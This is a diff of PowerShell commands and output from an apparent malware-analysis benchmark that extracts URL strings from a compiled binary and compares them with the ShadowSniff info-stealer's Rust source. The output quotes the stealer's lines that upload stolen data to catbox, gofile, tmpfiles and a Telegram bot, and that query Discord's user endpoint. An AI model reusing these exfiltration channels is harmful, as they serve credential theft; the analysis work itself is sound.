@@ -1,0 +1,131 @@
+& "C:\Program Files\IDA Professional 9.4\idat.exe" -A "-Sevaluation\bench_out\stengs\_wrapper.py" evaluation\bench_out\stengs\stengs
+python framework\export\extract_slices.py evaluation\bench_out\stengs\facts.json evaluation\bench_out\stengs\stage2.json
+python framework\classify.py evaluation\bench_out\stengs\stage2.json evaluation\bench_out\stengs\stage3.json
+python framework\assemble.py evaluation\bench_out\stengs\stage3.json evaluation\bench_out\stengs\stage4.json
+$env:FLOSS_CACHE_ENABLE = "0"
+cmd /c "evaluation\floss.exe -j CaseStudy\stengs > evaluation\bench_out\stengs\floss_default.json"
+cmd /c "evaluation\floss.exe -j --language rust CaseStudy\stengs > evaluation\bench_out\stengs\floss_rust.json"
+
+Get-ChildItem -Path "CaseStudy\GT\OriginalRepo\ShadowSniff-master" -Recurse -Filter "*.rs" |
+  Where-Object { $_.FullName -notmatch "\\builder\\" } |
+  Select-String -Pattern "https?://" |
+  Where-Object { $_.Line.Trim() -notmatch "^(//|\*)" } |
+  ForEach-Object { "$($_.Filename):$($_.LineNumber) -> $($_.Line.Trim())" }
+
+(Get-Content "evaluation\bench_out\stengs\stage2.json" -Raw | ConvertFrom-Json).artifacts |
+  Where-Object { $_.text -match "https?://" } | Select-Object id, exact, recovery, text
+(Get-Content "evaluation\bench_out\stengs\stage4.json" -Raw | ConvertFrom-Json).channels |
+  Select-Object id, status, sink_kind, callee, raw
+$j = Get-Content "evaluation\bench_out\stengs\floss_rust.json" -Raw | ConvertFrom-Json
+$j.strings.PSObject.Properties | Where-Object { $_.Name -ne "language_strings_missed" } |
+  ForEach-Object { $c = $_.Name; $_.Value | Where-Object { $_.string -match "https?://" } | ForEach-Object { "$c -> $($_.string)" } }
+
+
+Running:
+PS C:\Users\Arti\source\repos\BLL> Get-ChildItem -Path "CaseStudy\GT\OriginalRepo\ShadowSniff-master" -Recurse -Filter "*.rs" |
+>>   Where-Object { $_.FullName -notmatch "\\builder\\" } |
+>>   Select-String -Pattern "https?://" |
+>>   Where-Object { $_.Line.Trim() -notmatch "^(//|\*)" } |
+>>   ForEach-Object { "$($_.Filename):$($_.LineNumber) -> $($_.Line.Trim())" }
+lib.rs:118 -> init_ip_info(s!("https://ipinfo.io/json"), |value| {
+lib.rs:132 -> init_ip_info(s!("https://ip.wtf"), |value| {
+catbox.rs:71 -> let response = Request::post("https://catbox.moe/user/api.php")
+discord_webhook.rs:165 -> "url": "https://github.com/sqlerrorthing/ShadowSniff"
+gofile.rs:50 -> let response = base_upload(name, s!("https://upload.gofile.io/uploadFile"), bytes)?;
+telegram_bot.rs:142 -> parts.push("\n<i>by <a href=\"https://github.com/sqlerrorthing/ShadowSniff\">SnadowSniff</a>, made with ❤️</i>".to_string());
+telegram_bot.rs:312 -> "https://api.telegram.org/bot{}/{}",
+tmpfiles.rs:62 -> let response = base_upload(name, s!("https://tmpfiles.org/api/v1/upload"), bytes)?;
+passwords.rs:72 -> 👉 PasswordFox by NirSoft https://www.nirsoft.net/utils/passwordfox.html
+discord.rs:228 -> let resp = Request::get(s!("https://discord.com/api/v9/users/@me"))
+discord.rs:234 -> .header(s!("Referer"), s!("https://discord.com/channels/@me"))
+PS C:\Users\Arti\source\repos\BLL>
+PS C:\Users\Arti\source\repos\BLL> (Get-Content "evaluation\bench_out\stengs\stage2.json" -Raw | ConvertFrom-Json).artifacts |
+>>   Where-Object { $_.text -match "https?://" } | Select-Object id, exact, recovery, text
+
+id   exact recovery      text
+--   ----- --------      ----
+A11   True call_argument ...
+A44   True decoded       https://discord.com/api/v9/users/@me
+A152  True decoded       https://ip.wtf
+A155  True decoded       https://ipinfo.io/json
+A230  True call_argument https://catbox.moe/user/api.php
+A283 False ida_string     PasswordFox by NirSoft https://www.nirsoft.net/utils/passwordfox.html...
+A532 False ida_string    https://api.telegram.org/bot
+
+
+PS C:\Users\Arti\source\repos\BLL> (Get-Content "evaluation\bench_out\stengs\stage4.json" -Raw | ConvertFrom-Json).channels |
+>>   Select-Object id, status, sink_kind, callee, raw
+
+
+id        : CH1
+status    : ambiguous
+sink_kind : unknown
+callee    : sub_140035381
+raw       : https://discord.com/api/v9/users/@me
+
+id        : CH2
+status    : ambiguous
+sink_kind : memory_copy
+callee    : memcpy
+raw       : https://discord.com/api/v9/users/@me
+
+id        : CH3
+status    : ambiguous
+sink_kind : unknown
+callee    : sub_140032DB4
+raw       : https://ip.wtf
+
+id        : CH4
+status    : ambiguous
+sink_kind : unknown
+callee    : sub_14000E127
+raw       : https://ip.wtf
+
+id        : CH5
+status    : ambiguous
+sink_kind : memory_copy
+callee    : memcpy
+raw       : https://ip.wtf
+
+id        : CH6
+status    : ambiguous
+sink_kind : unknown
+callee    : sub_140032DB4
+raw       : https://ipinfo.io/json
+
+id        : CH7
+status    : ambiguous
+sink_kind : unknown
+callee    : sub_14000E127
+raw       : https://ipinfo.io/json
+
+id        : CH8
+status    : ambiguous
+sink_kind : memory_copy
+callee    : memcpy
+raw       : https://ipinfo.io/json
+
+id        : CH9
+status    : ambiguous
+sink_kind : unknown
+callee    : sub_14000E127
+raw       : https://catbox.moe/user/api.php
+
+id        : CH10
+status    : ambiguous
+sink_kind : memory_copy
+callee    : memcpy
+raw       : https://catbox.moe/user/api.php
+
+
+
+PS C:\Users\Arti\source\repos\BLL> $j = Get-Content "evaluation\bench_out\stengs\floss_rust.json" -Raw | ConvertFrom-Json
+PS C:\Users\Arti\source\repos\BLL> $j.strings.PSObject.Properties | Where-Object { $_.Name -ne "language_strings_missed" } |
+>>   ForEach-Object { $c = $_.Name; $_.Value | Where-Object { $_.string -match "https?://" } | ForEach-Object { "$c -> $($_.string)" } }
+language_strings -> <i>by <a href="https://github.com/sqlerrorthing/ShadowSniff">SnadowSniff</a>, made with ❤
+language_strings -> https://api.telegram.org/bot
+language_strings -> https://catbox.moe/user/api.php
+static_strings -> <i>by <a href="https://github.com/sqlerrorthing/ShadowSniff">SnadowSniff</a>, made with
+static_strings ->  PasswordFox by NirSoft https://www.nirsoft.net/utils/passwordfox.html
+static_strings -> https://api.telegram.org/bot
+static_strings -> Jhttps://catbox.moe/user/api.php
